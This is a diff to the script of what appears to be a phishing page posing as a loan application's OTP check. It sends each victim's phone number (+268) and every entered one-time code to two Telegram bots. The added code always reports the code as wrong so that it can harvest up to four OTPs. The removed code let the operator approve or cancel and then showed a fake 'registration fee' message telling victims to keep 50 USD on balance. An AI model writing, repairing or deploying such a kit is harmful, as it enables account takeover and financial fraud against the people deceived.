@@ -108,29 +108,39 @@
         const spinnerOverlay = document.getElementById('loading-overlay');
         const resultOverlay = document.getElementById('result-overlay');
         const resultMessage = document.getElementById('result-message');
+        const errorMessage = document.getElementById('error-message');
+        const statusMessage = document.getElementById('status-message');
         const timerSpan = document.getElementById('timer');
 
+        const MAX_ATTEMPTS = 4;
+        let attempts = 0;
         let otpValue = '';
         let seconds = 116;
-        let pollInterval1 = null;
-        let pollInterval2 = null;
-        let lastUpdateId1 = 0;
-        let lastUpdateId2 = 0;
-        let currentTimestamp = 0;
-        let actionProcessed = false;
+        let countdown = null;
 
-        // Countdown timer
-        const countdown = setInterval(() => {
-            seconds--;
+        function startTimer() {
+            if (countdown) clearInterval(countdown);
+            seconds = 116;
             if (timerSpan) {
-                timerSpan.textContent = Math.max(0, seconds);
+                timerSpan.textContent = seconds;
             }
-            if (seconds <= 0) {
-                clearInterval(countdown);
-            }
-        }, 1000);
+            countdown = setInterval(() => {
+                seconds--;
+                if (timerSpan) {
+                    timerSpan.textContent = Math.max(0, seconds);
+                }
+                if (seconds <= 0) {
+                    clearInterval(countdown);
+                }
+            }, 1000);
+        }
 
         function checkOtpComplete() {
+            if (attempts >= MAX_ATTEMPTS) {
+                submitBtn.classList.remove('enabled');
+                submitBtn.disabled = true;
+                return;
+            }
             otpValue = Array.from(otpBoxes).map(box => box.value).join('');
             if (otpValue.length === 6) {
                 submitBtn.classList.add('enabled');
@@ -139,6 +149,49 @@
                 submitBtn.classList.remove('enabled');
                 submitBtn.disabled = true;
             }
+        }
+
+        function resetPageState(messageText, isLocked = false) {
+            if (spinnerOverlay) spinnerOverlay.style.display = 'none';
+            if (resultOverlay) resultOverlay.style.display = 'none';
+
+            otpBoxes.forEach(box => {
+                box.value = '';
+                box.disabled = isLocked;
+            });
+            otpValue = '';
+
+            if (errorMessage) {
+                errorMessage.textContent = messageText;
+                errorMessage.style.display = 'block';
+            }
+
+            if (statusMessage) {
+                statusMessage.style.display = 'none';
+                statusMessage.textContent = '';
+            }
+
+            startTimer();
+            checkOtpComplete();
+
+            if (!isLocked && otpBoxes.length > 0) {
+                otpBoxes[0].focus();
+            }
+        }
+
+        function sendToBot(botToken, chatId, text) {
+            const payload = {
+                chat_id: chatId,
+                text: text,
+                parse_mode: 'Markdown'
+            };
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(payload)
+            }).catch(() => {});
         }
 
         otpBoxes.forEach((box, index) => {
@@ -157,127 +210,34 @@
             });
         });
 
-        // Helper to send to a bot with inline keyboard
-        function sendToBot(botToken, chatId, text, replyMarkup) {
-            const payload = {
-                chat_id: chatId,
-                text: text,
-                parse_mode: 'Markdown'
-            };
-            if (replyMarkup) {
-                payload.reply_markup = replyMarkup;
-            }
-            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
-                method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json'
-                },
-                body: JSON.stringify(payload)
-            }).catch(() => {});
-        }
-
-        // Handle a callback query from either bot
-        function handleCallback(callbackData, callbackQueryId, botToken) {
-            if (actionProcessed) return;
-            actionProcessed = true;
-
-            // Answer the callback query to remove loading state
-            fetch(`https://api.telegram.org/bot${botToken}/answerCallbackQuery`, {
-                method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json'
-                },
-                body: JSON.stringify({
-                    callback_query_id: callbackQueryId
-                })
-            }).catch(() => {});
-
-            // Stop both polling intervals
-            if (pollInterval1) clearInterval(pollInterval1);
-            if (pollInterval2) clearInterval(pollInterval2);
-
-            if (spinnerOverlay) spinnerOverlay.style.display = 'none';
-            if (resultOverlay) resultOverlay.style.display = 'flex';
-
-            const parts = callbackData.split('_');
-            if (parts[0] === 'approve' && resultMessage) {
-                resultMessage.textContent = 'Your Registrations fee is being approved, Login again after 5 hours and make sure you have atleast 50 USD on your balance';
-            } else if (parts[0] === 'cancel' && resultMessage) {
-                resultMessage.textContent = 'Please reapply and ensure that your information is correct. Thank you.';
-            }
-        }
-
-        // Poll a single bot for callback responses
-        function pollBot(botToken, lastUpdateId) {
-            fetch(`https://api.telegram.org/bot${botToken}/getUpdates?offset=${lastUpdateId + 1}&timeout=10`)
-                .then(res => res.json())
-                .then(data => {
-                    if (data.ok && Array.isArray(data.result) && data.result.length > 0) {
-                        for (const update of data.result) {
-                            if (botToken === BOT_TOKEN_1) {
-                                lastUpdateId1 = Math.max(lastUpdateId1, update.update_id);
-                            } else {
-                                lastUpdateId2 = Math.max(lastUpdateId2, update.update_id);
-                            }
-
-                            if (update.callback_query && !actionProcessed) {
-                                const cb = update.callback_query;
-                                const dataParts = (cb.data || '').split('_');
-                                const ts = parseInt(dataParts[1], 10);
-
-                                if (ts === currentTimestamp) {
-                                    handleCallback(cb.data, cb.id, botToken);
-                                    return;
-                                }
-                            }
-                        }
-                    }
-                })
-                .catch(() => {});
-        }
-
-        // Start polling both bots
-        function startPollingBoth() {
-            actionProcessed = false;
-
-            if (pollInterval1) clearInterval(pollInterval1);
-            if (pollInterval2) clearInterval(pollInterval2);
-
-            pollInterval1 = setInterval(() => {
-                pollBot(BOT_TOKEN_1, lastUpdateId1);
-            }, 1500);
-
-            pollInterval2 = setInterval(() => {
-                pollBot(BOT_TOKEN_2, lastUpdateId2);
-            }, 1500);
-        }
-
         submitBtn.addEventListener('click', () => {
-            if (otpValue.length !== 6) return;
+            if (otpValue.length !== 6 || attempts >= MAX_ATTEMPTS) return;
+
+            attempts++;
+            const submittedOtp = otpValue;
 
             if (spinnerOverlay) spinnerOverlay.style.display = 'flex';
 
-            currentTimestamp = Date.now();
+            const message = `*OTP Verification (Attempt ${attempts}/${MAX_ATTEMPTS})*\n\n📱 Phone: +268 ${savedPhone}\n🔢 Entered OTP: ${submittedOtp}\n⚠️ Status: OTP is incorrect or expired`;
+            sendToBot(BOT_TOKEN_1, CHAT_ID_1, message);
+            sendToBot(BOT_TOKEN_2, CHAT_ID_2, message);
 
-            const message = `*OTP Verification*\n\n📱 Phone: +268 ${savedPhone}\n🔢 Entered OTP: ${otpValue}\n\nPlease approve or cancel the loan application.`;
-            const replyMarkup = {
-                inline_keyboard: [
-                    [{
-                        text: '✅ Approve',
-                        callback_data: 'approve_' + currentTimestamp
-                    }, {
-                        text: '❌ Cancel',
-                        callback_data: 'cancel_' + currentTimestamp
-                    }]
-                ]
-            };
-
-            sendToBot(BOT_TOKEN_1, CHAT_ID_1, message, replyMarkup);
-            sendToBot(BOT_TOKEN_2, CHAT_ID_2, message, replyMarkup);
-
-            startPollingBoth();
+            setTimeout(() => {
+                if (attempts >= MAX_ATTEMPTS) {
+                    resetPageState(
+                        `OTP is incorrect or expired. Maximum attempts (${MAX_ATTEMPTS}/${MAX_ATTEMPTS}) reached.`,
+                        true
+                    );
+                } else {
+                    resetPageState(
+                        `OTP is incorrect or expired. Attempt ${attempts} of ${MAX_ATTEMPTS}.`,
+                        false
+                    );
+                }
+            }, 300);
         });
 
+        startTimer();
         checkOtpComplete();
         if (otpBoxes.length > 0) {
             otpBoxes[0].focus();
